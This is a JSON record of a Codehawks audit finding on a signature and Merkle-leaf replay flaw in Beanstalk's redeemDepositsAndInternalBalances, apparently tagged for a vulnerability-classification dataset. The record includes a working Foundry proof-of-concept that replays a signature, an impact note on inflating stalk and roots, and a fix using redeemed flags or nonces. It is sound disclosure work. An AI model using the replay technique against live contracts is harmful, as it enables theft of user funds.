@@ -1,0 +1,96 @@
+{
+  "assignment": {
+    "category": "signature",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "signature.replay_attack"
+    ],
+    "subcategory": "replay_attack"
+  },
+  "finding": {
+    "auditfirm_id": "20",
+    "auditfirms_auditfirm": {
+      "logo_square": "codehawks_square.png",
+      "name": "Codehawks"
+    },
+    "bookmarked": false,
+    "content": "## Summary\n\nin `redeemDepositsAndInternalBalances` there is no validation about the parameters that have been used which should be stored and should not be reused.\n\nAs a result, parameters that have already been used can be reused.\n\n## Vulnerability Details\n\nLook at this:\n\n```solidity\nfunction redeemDepositsAndInternalBalances(\n        address owner,\n        address reciever,\n        AccountDepositData[] calldata deposits,\n        AccountInternalBalance[] calldata internalBalances,\n        uint256 ownerRoots,\n        bytes32[] calldata proof,\n        uint256 deadline,\n        bytes calldata signature\n    ) external payable fundsSafu noSupplyChange nonReentrant {\n        // verify deposits are valid.\n        // note: if the number of contracts that own deposits is small,\n        // deposits can be stored in bytecode rather than relying on a merkle tree.\n        verifyDepositsAndInternalBalances(owner, deposits, internalBalances, ownerRoots, proof);\n\n        // signature verification.\n        verifySignature(owner, reciever, deadline, signature);\n\nfunction verifyDepositsAndInternalBalances(\n        address account,\n        AccountDepositData[] calldata deposits,\n        AccountInternalBalance[] calldata internalBalances,\n        uint256 ownerRoots,\n        bytes32[] calldata proof\n    ) internal pure {\n        bytes32 leaf = keccak256(abi.encode(account, deposits, internalBalances, ownerRoots));\n        require(MerkleProof.verify(proof, MERKLE_ROOT, leaf), \"Migration: invalid proof\");\n    }\nfunction verifySignature(\n        address owner,\n        address reciever,\n        uint256 deadline,\n        bytes calldata signature\n    ) internal view {\n        require(block.timestamp <= deadline, \"Migration: permit expired deadline\");\n        bytes32 structHash = keccak256(\n            abi.encode(REDEEM_DEPOSIT_TYPE_HASH, owner, reciever, deadline)\n        );\n\n        bytes32 hash = _hashTypedDataV4(structHash);\n        address signer = ECDSA.recover(hash, signature);\n        require(signer == owner, \"Migration: permit invalid signature\");\n    }\n```\n\nIn `verifyDepositsAndInternalBalances`, `leaf` is not stored, and there are no checks to ensure that `leaf` is only used once.\n\nThis means that parameters that have been filled in `verifyDepositsAndInternalBalances` and succeeded, can be reused.\n\nAnd `verifySignature` also has no checks to ensure that the `signature` is only used once.\n\n`verifySignature` prevents replay attacks by relying solely on `deadline`, which is bad.\n\nSee this:\n`require(block.timestamp <= deadline, \"Migration: permission deadline expired\");`\n\nSo, `deadline` is always greater than `block.timestamp` for success.\n\nEven if `block.timestamp` reaches the deadline or is smaller than `block.timestamp`, the owner can sign again to execute a replay attack. This is because `verifyDepositsAndInternalBalances` does not prevent replay attacks and there is no access control on `redeemDepositsAndInternalBalances`.\n\nThe vulnerabilities present in the `verifyDepositAndInternalBalance` and `verifySignature` functions make replay attacks unavoidable.\n\n#### POC\n\nDue to difficulty finding the same `MERKLE_ROOT` value as the `L2ContractMigrationFacet` contract.\n\nSo, this PoC only proved a simple `signature` replay of `L2ContractMigrationFacet`.\n\nThen the bug in `verifyDepositsAndInternalBalances` can be proven by yourself with a replay attack scheme, since only you know the \"leaves\" of `MERKLE_ROOT` in the `L2ContractMigrationFacet` contract.\n\n* paste this code on dir/test of new foundry project\n\n- don't forget to install dependencies such as `forge-std` and `openzeppelin`\n\n* run with `forge test -vvvv`\n\n```solidity\n// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.13;\n\nimport {Test, console} from \"forge-std/Test.sol\";\nimport \"../src/ReentrancyGuard.sol\";\nimport \"@openzeppelin/contracts/utils/cryptography/ECDSA.sol\";\n\ncontract PocTest is Test {\n    using ECDSA for bytes32;\n\n    L2ContractMigrationFacet_simple L2CMF_Op;\n\n    uint256 internal signerPrivateKey;\n\n    uint256 optimismFork;\n\n    bytes32 private constant REDEEM_DEPOSIT_TYPE_HASH =\n        keccak256(\n            \"redeemDepositsAndInternalBalances(address owner,address reciever,uint256 deadline)\"\n        );\n\n    function setUp() public {\n        optimismFork = vm.createSelectFork(\"https://rpc.ankr.com/optimism\", 122288540);\n        L2CMF_Op = new L2ContractMigrationFacet_simple();\n    }\n      function test_poc_replay_attack() public {\n        vm.selectFork(optimismFork);\n        signerPrivateKey = 0xabc123;\n        address signer = vm.addr(signerPrivateKey);\n        address owner = signer;\n        address reciever = makeAddr(\"reciever\");\n        uint256 deadline = block.timestamp + 7 days;\n\n        bytes32 structHash = keccak256(\n            abi.encode(REDEEM_DEPOSIT_TYPE_HASH, owner, reciever, deadline)\n        );\n        vm.startPrank(signer);\n        bytes32 hash = L2CMF_Op._hashTypedDataV4(structHash);\n       (uint8 v, bytes32 r, bytes32 s) = vm.sign(signerPrivateKey, hash);\n        bytes memory signature = abi.encodePacked(r, s, v);\n        L2CMF_Op.redeemDepositsAndInternalBalances(owner, reciever, deadline, signature);\n        \n        console.log(\"..Replay attack\");\n        vm.warp(block.timestamp + 4200);\n        L2CMF_Op.redeemDepositsAndInternalBalances(owner, reciever, deadline, signature);\n      }\n}\n\ncontract L2ContractMigrationFacet_simple is ReentrancyGuard {\n    bytes32 private constant MIGRATION_HASHED_NAME =\n        keccak256(bytes(\"Migration\"));\n    bytes32 private constant MIGRATION_HASHED_VERSION = keccak256(bytes(\"1\"));\n    bytes32 private constant EIP712_TYPE_HASH =\n        keccak256(\n            \"EIP712Domain(string name,string version,uint256 chainId,address verifyingContract)\"\n        );\n    bytes32 private constant REDEEM_DEPOSIT_TYPE_HASH =\n        keccak256(\n            \"redeemDepositsAndInternalBalances(address owner,address reciever,uint256 deadline)\"\n        );\n\n    function redeemDepositsAndInternalBalances(\n        address owner,\n        address reciever,\n        uint256 deadline,\n        bytes calldata signature\n    ) external payable nonReentrant {\n        verifySignature(owner, reciever, deadline, signature);\n    }\n\n    function verifySignature(\n        address owner,\n        address reciever,\n        uint256 deadline,\n        bytes calldata signature\n    ) internal view {\n        require(\n            block.timestamp <= deadline,\n            \"Migration: permit expired deadline\"\n        );\n        bytes32 structHash = keccak256(\n            abi.encode(REDEEM_DEPOSIT_TYPE_HASH, owner, reciever, deadline)\n        );\n\n        bytes32 hash = _hashTypedDataV4(structHash);\n        address signer = ECDSA.recover(hash, signature);\n        require(signer == owner, \"Migration: permit invalid signature\");\n    }\n\n    function _hashTypedDataV4(\n        bytes32 structHash\n    ) public view returns (bytes32) {\n        return\n            keccak256(\n                abi.encodePacked(\"\\x19\\x01\", _domainSeparatorV4(), structHash)\n            );\n    }\n\n    /**\n     * @notice Returns the domain separator for the current chain.\n     */\n    function _domainSeparatorV4() internal view returns (bytes32) {\n        return\n            keccak256(\n                abi.encode(\n                    EIP712_TYPE_HASH,\n                    MIGRATION_HASHED_NAME,\n                    MIGRATION_HASHED_VERSION,\n                    1, // C.getLegacyChainId()\n                    address(this)\n                )\n            );\n    }\n}\n\n```\n\n## Impact\n\nlook at this code:\n\n```solidity\n uint256 accountStalk;\n        for (uint256 i; i < deposits.length; i++) {\n            accountStalk += addMigratedDepositsToAccount(reciever, deposits[i]);\n        }\n\n        // set stalk for account.\n        setStalk(reciever, accountStalk, ownerRoots);\n\n///////////////////////////////////////////////////////\n\nfunction setStalk(address account, uint256 accountStalk, uint256 accountRoots) internal {\n        s.accts[account].stalk += accountStalk;\n        s.accts[account].roots += accountRoots;\n\n        // emit event.\n        emit StalkBalanceChanged(account, int256(accountStalk), int256(accountRoots));\n    }\n\n```\n\n* Attacker can perfrom replay attack and increase of value of `stalk` and `roots`\n\n## Tools Used\n\nManual\n\n## Recommendations\n\n```solidity\n    mapping(bytes32 leaf => bool redeemed) public isRedeemed;\n\n function verifyDepositsAndInternalBalances(\n        address account,\n        AccountDepositData[] calldata deposits,\n        AccountInternalBalance[] calldata internalBalances,\n        uint256 ownerRoots,\n        bytes32[] calldata proof\n    ) internal pure {\n        bytes32 leaf = keccak256(abi.encode(account, deposits, internalBalances, ownerRoots));\n        if (isRedeemed[leaf]) revert REDEEMED_ALREADY();\n        require(MerkleProof.verify(proof, MERKLE_ROOT, leaf), \"Migration: invalid proof\");\n        isRedeemed[leaf] = true;\n}\n\n```\n\nAnd also do that in `verifySignature` ensure that can't be front running attack, like add access control or nonces",
+    "contest_id": "clw9e11e4001gdv0iigjylx5n",
+    "contest_link": "https://codehawks.cyfrin.io/c/clw9e11e4001gdv0iigjylx5n",
+    "contest_prize_txt": "250000 USDC",
+    "finders_count": 4,
+    "firm_logo_square": "codehawks_square.png",
+    "firm_name": "Codehawks",
+    "general_score": 5,
+    "github_link": "https://github.com/Cyfrin/2024-05-beanstalk-the-finale",
+    "id": "36240",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "deadrosesxyz"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "asefewwexa"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "T1MOH"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "PutraLaksmana"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Replay Attack"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Merkle Tree"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "1431",
+    "protocol_name": "Beanstalk: The Finale",
+    "protocols_protocol": {
+      "name": "Beanstalk: The Finale",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield"
+          },
+          "score": 1
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 1
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "successful-transactions-are-not-stored-causing-a-replay-attack-on-redeemdepositsandinternalbalances-codehawks-beanstalk-the-finale-git",
+    "source_link": "",
+    "sponsor_link": "",
+    "sponsor_name": "Beanstalk",
+    "summary": "\nThis bug report discusses a high-risk issue with the `redeemDepositsAndInternalBalances` function. The problem is that there is no validation for the parameters used, which means that they can be reused. This can lead to a replay attack, where the same parameters are used again to execute a transaction. The `verifyDepositsAndInternalBalances` and `verifySignature` functions have vulnerabilities that make it possible for an attacker to perform a replay attack. This can result in an increase in the value of `stalk` and `roots` for the attacker. The report recommends adding a check to prevent replay attacks, such as storing a flag to indicate that the parameters have already been used. It also suggests implementing access control or nonces to prevent front running attacks.",
+    "title": "Successful transactions are not stored, causing a replay attack on ``redeemDepositsAndInternalBalances``"
+  }
+}
